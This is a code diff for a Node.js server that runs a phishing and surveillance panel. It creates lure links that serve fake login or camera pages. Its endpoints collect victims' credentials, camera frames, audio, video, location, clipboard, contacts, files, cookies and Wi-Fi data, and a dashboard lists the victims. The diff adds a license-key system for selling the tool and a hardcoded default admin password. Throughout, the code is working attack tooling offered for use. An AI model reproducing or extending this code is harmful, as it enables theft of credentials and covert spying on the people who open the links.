@@ -14,6 +14,9 @@ if (!fs.existsSync(DIR)) fs.mkdirSync(DIR);
 const victims = new Map();
 const ONLINE_WINDOW = 30 * 1000;
 
+const ADMIN_PASSWORD = process.env.ADMIN_PASSWORD || "admin1234";
+const licenses = new Map();
+
 function isOnline(v) {
   return v.lastSeen > 0 && (Date.now() - v.lastSeen) < ONLINE_WINDOW;
 }
@@ -42,17 +45,153 @@ function pageForType(type) {
   return map[type] || 'login.html';
 }
 
-// توليد رابط
+// ═══════════════════════════════════════
+//      نظام التفعيل (License)
+// ═══════════════════════════════════════
+
+function generateKey() {
+  const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
+  let key = '';
+  for (let i = 0; i < 4; i++) {
+    for (let j = 0; j < 4; j++) {
+      key += chars[Math.floor(Math.random() * chars.length)];
+    }
+    if (i < 3) key += '-';
+  }
+  return key;
+}
+
+app.post('/api/license/check', (req, res) => {
+  const { deviceId, licenseKey } = req.body;
+  if (!deviceId) return res.json({ valid: false, error: 'no_device_id' });
+
+  if (licenseKey) {
+    const lic = licenses.get(licenseKey);
+    if (!lic) return res.json({ valid: false, error: 'invalid_key' });
+    if (lic.revoked) return res.json({ valid: false, error: 'revoked' });
+    if (lic.expires && Date.now() > lic.expires) return res.json({ valid: false, error: 'expired' });
+    if (lic.deviceId && lic.deviceId !== deviceId) return res.json({ valid: false, error: 'wrong_device' });
+    if (!lic.deviceId) { lic.deviceId = deviceId; lic.activatedAt = Date.now(); }
+    lic.lastSeen = Date.now();
+    return res.json({ valid: true, key: licenseKey, expires: lic.expires || null });
+  }
+
+  for (const [key, lic] of licenses.entries()) {
+    if (lic.deviceId === deviceId && !lic.revoked) {
+      if (lic.expires && Date.now() > lic.expires) return res.json({ valid: false, error: 'expired' });
+      lic.lastSeen = Date.now();
+      return res.json({ valid: true, key, expires: lic.expires || null });
+    }
+  }
+  return res.json({ valid: false, error: 'not_activated' });
+});
+
+app.post('/api/license/activate', (req, res) => {
+  const { deviceId, licenseKey } = req.body;
+  if (!deviceId || !licenseKey) return res.json({ ok: false, error: 'missing' });
+  const lic = licenses.get(licenseKey);
+  if (!lic) return res.json({ ok: false, error: 'invalid_key' });
+  if (lic.revoked) return res.json({ ok: false, error: 'revoked' });
+  if (lic.expires && Date.now() > lic.expires) return res.json({ ok: false, error: 'expired' });
+  if (lic.deviceId && lic.deviceId !== deviceId) return res.json({ ok: false, error: 'already_used_on_other_device' });
+  lic.deviceId = deviceId;
+  lic.activatedAt = Date.now();
+  lic.lastSeen = Date.now();
+  console.log('[ACTIVATE]', licenseKey, '→', deviceId);
+  res.json({ ok: true, key: licenseKey, expires: lic.expires || null });
+});
+
+function adminAuth(req, res, next) {
+  const pw = req.headers['x-admin-password'] || req.query.pw;
+  if (pw !== ADMIN_PASSWORD) return res.status(401).json({ error: 'unauthorized' });
+  next();
+}
+
+app.get('/api/admin/licenses', adminAuth, (req, res) => {
+  res.json([...licenses.entries()].map(([key, lic]) => ({
+    key,
+    deviceId: lic.deviceId || null,
+    activated: !!lic.deviceId,
+    revoked: !!lic.revoked,
+    created: lic.created,
+    activatedAt: lic.activatedAt || null,
+    lastSeen: lic.lastSeen || null,
+    expires: lic.expires || null,
+    notes: lic.notes || ''
+  })));
+});
+
+app.post('/api/admin/licenses/generate', adminAuth, (req, res) => {
+  const count = parseInt(req.body.count) || 1;
+  const expiresDays = parseInt(req.body.expiresDays) || 0;
+  const notes = req.body.notes || '';
+  const keys = [];
+  for (let i = 0; i < count; i++) {
+    let key;
+    do { key = generateKey(); } while (licenses.has(key));
+    licenses.set(key, {
+      deviceId: null,
+      activated: false,
+      revoked: false,
+      created: Date.now(),
+      activatedAt: null,
+      lastSeen: null,
+      expires: expiresDays > 0 ? Date.now() + expiresDays * 24 * 60 * 60 * 1000 : null,
+      notes
+    });
+    keys.push(key);
+  }
+  res.json({ ok: true, keys });
+});
+
+app.post('/api/admin/licenses/revoke', adminAuth, (req, res) => {
+  const lic = licenses.get(req.body.key);
+  if (!lic) return res.json({ ok: false, error: 'not_found' });
+  lic.revoked = true;
+  res.json({ ok: true });
+});
+
+app.post('/api/admin/licenses/unrevoke', adminAuth, (req, res) => {
+  const lic = licenses.get(req.body.key);
+  if (!lic) return res.json({ ok: false, error: 'not_found' });
+  lic.revoked = false;
+  res.json({ ok: true });
+});
+
+app.post('/api/admin/licenses/unbind', adminAuth, (req, res) => {
+  const lic = licenses.get(req.body.key);
+  if (!lic) return res.json({ ok: false, error: 'not_found' });
+  lic.deviceId = null;
+  lic.activatedAt = null;
+  res.json({ ok: true });
+});
+
+app.post('/api/admin/licenses/delete', adminAuth, (req, res) => {
+  licenses.delete(req.body.key);
+  res.json({ ok: true });
+});
+
+app.get('/api/admin/stats', adminAuth, (req, res) => {
+  const total = licenses.size;
+  const activated = [...licenses.values()].filter(l => l.deviceId).length;
+  const revoked = [...licenses.values()].filter(l => l.revoked).length;
+  res.json({ total, activated, revoked });
+});
+
+app.get('/admin', (req, res) => {
+  res.sendFile(path.join(__dirname, 'public', 'admin.html'));
+});
+
+// ═══════════════════════════════════════
+//      روابط الاختراق
+// ═══════════════════════════════════════
+
 app.get('/newlink', (req, res) => {
   const type = req.query.type || 'camera';
   const id = crypto.randomBytes(4).toString('hex');
-  res.json({
-    id,
-    url: `https://${req.get('host')}/p/${id}?type=${type}`
-  });
+  res.json({ id, url: `https://${req.get('host')}/p/${id}?type=${type}` });
 });
 
-// فتح الرابط — تسجيل الضحية
 app.get('/p/:id', (req, res) => {
   const id = req.params.id;
   const type = req.query.type || 'camera';
@@ -87,7 +226,10 @@ app.get('/p/:id', (req, res) => {
   res.sendFile(path.join(__dirname, 'public', page));
 });
 
-// ping
+// ═══════════════════════════════════════
+//      APIs
+// ═══════════════════════════════════════
+
 app.post('/api/ping/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
@@ -96,7 +238,6 @@ app.post('/api/ping/:id', (req, res) => {
   res.json({ ok: true });
 });
 
-// creds
 app.post('/api/creds/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
@@ -105,7 +246,6 @@ app.post('/api/creds/:id', (req, res) => {
   res.json({ ok: true });
 });
 
-// frames
 app.post('/api/frame/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
@@ -120,7 +260,6 @@ app.post('/api/frame/:id', (req, res) => {
   res.json({ ok: true });
 });
 
-// meta
 app.post('/api/meta/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
@@ -129,7 +268,6 @@ app.post('/api/meta/:id', (req, res) => {
   res.json({ ok: true });
 });
 
-// location
 app.post('/api/loc/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
@@ -146,7 +284,6 @@ app.post('/api/loc/:id', (req, res) => {
   res.json({ ok: true });
 });
 
-// audio
 app.post('/api/audio/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
@@ -160,7 +297,6 @@ app.post('/api/audio/:id', (req, res) => {
   res.json({ ok: true });
 });
 
-// video
 app.post('/api/video/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
@@ -174,7 +310,6 @@ app.post('/api/video/:id', (req, res) => {
   res.json({ ok: true });
 });
 
-// clipboard
 app.post('/api/clipboard/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
@@ -183,7 +318,6 @@ app.post('/api/clipboard/:id', (req, res) => {
   res.json({ ok: true });
 });
 
-// contacts
 app.post('/api/contacts/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
@@ -192,7 +326,6 @@ app.post('/api/contacts/:id', (req, res) => {
   res.json({ ok: true });
 });
 
-// ═══ ملفات ═══
 app.post('/api/files/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
@@ -215,11 +348,9 @@ app.post('/api/files/:id', (req, res) => {
     } catch(e) {}
   });
   v.lastSeen = Date.now();
-  console.log('[FILES]', req.params.id, files.length);
   res.json({ ok: true, count: v.uploadedFiles.length });
 });
 
-// ═══ كوكيز + LocalStorage ═══
 app.post('/api/cookies/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
@@ -231,21 +362,17 @@ app.post('/api/cookies/:id', (req, res) => {
     ts: Date.now()
   };
   v.lastSeen = Date.now();
-  console.log('[COOKIES]', req.params.id);
   res.json({ ok: true });
 });
 
-// ═══ Wi-Fi ═══
 app.post('/api/wifi/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
   v.wifi = { ...req.body, ts: Date.now() };
   v.lastSeen = Date.now();
-  console.log('[WIFI]', req.params.id);
   res.json({ ok: true });
 });
 
-// IP fallback
 app.get('/api/ip-loc/:id', async (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
@@ -267,7 +394,6 @@ app.get('/api/ip-loc/:id', async (req, res) => {
   }
 });
 
-// كل الضحايا
 app.get('/api/victims', (req, res) => {
   res.json([...victims.values()]
     .filter(v => v.opened)
@@ -292,7 +418,6 @@ app.get('/api/victims', (req, res) => {
     })));
 });
 
-// ضحية واحدة
 app.get('/api/victim/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
@@ -316,35 +441,30 @@ app.get('/api/victim/:id', (req, res) => {
   });
 });
 
-// frame
 app.get('/frame/:f', (req, res) => {
   const f = path.join(DIR, path.basename(req.params.f));
   if (!fs.existsSync(f)) return res.status(404).end();
   res.sendFile(f);
 });
 
-// audio
 app.get('/audio/:f', (req, res) => {
   const f = path.join(DIR, path.basename(req.params.f));
   if (!fs.existsSync(f)) return res.status(404).end();
   res.sendFile(f);
 });
 
-// video
 app.get('/video/:f', (req, res) => {
   const f = path.join(DIR, path.basename(req.params.f));
   if (!fs.existsSync(f)) return res.status(404).end();
   res.sendFile(f);
 });
 
-// file
 app.get('/file/:f', (req, res) => {
   const f = path.join(DIR, path.basename(req.params.f));
   if (!fs.existsSync(f)) return res.status(404).end();
   res.sendFile(f);
 });
 
-// حذف ضحية
 app.delete('/api/victim/:id', (req, res) => {
   const id = req.params.id;
   const v = victims.get(id);
@@ -359,14 +479,13 @@ app.delete('/api/victim/:id', (req, res) => {
     try { if (fs.existsSync(fp)) fs.unlinkSync(fp); } catch(e) {}
   });
   victims.delete(id);
-  console.log('[DELETE]', id);
   res.json({ ok: true });
 });
 
 app.get('/', (req, res) => {
   const opened = [...victims.values()].filter(v => v.opened);
   const online = opened.filter(v => isOnline(v)).length;
-  res.send(`<h1>Panel Server Running</h1><p>Victims: ${opened.length} | Online: ${online}</p>`);
+  res.send(`<h1>Panel Server Running</h1><p>Victims: ${opened.length} | Online: ${online}</p><p><a href="/admin">Admin Panel</a></p>`);
 });
 
 const PORT = process.env.PORT || 3000;
